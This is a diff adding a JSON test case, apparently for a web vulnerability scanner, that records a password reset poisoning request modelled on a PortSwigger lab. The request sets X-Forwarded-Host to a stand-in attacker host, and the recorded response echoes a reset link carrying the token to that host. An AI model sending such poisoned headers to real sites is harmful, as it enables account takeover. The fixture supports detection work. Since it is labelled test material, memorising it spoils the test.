@@ -1,0 +1,30 @@
+{
+  "id": "RESET-V003",
+  "family": "password_reset",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Password reset poisoning (reflected link)",
+  "description": "API reset request whose response echoes the reset link built from X-Forwarded-Host",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://lab.local/api/password/forgot",
+      "headers": {
+        "Host": "lab.local",
+        "X-Forwarded-Host": "exploit-server.net",
+        "Content-Type": "application/json"
+      },
+      "body": "{\"email\": \"carlos@lab.local\"}",
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"sent\", \"preview\": \"https://exploit-server.net/reset?token=[hidden]\"}"
+    }
+  },
+  "expected": [
+    "Password reset link built from attacker-controlled host"
+  ]
+}
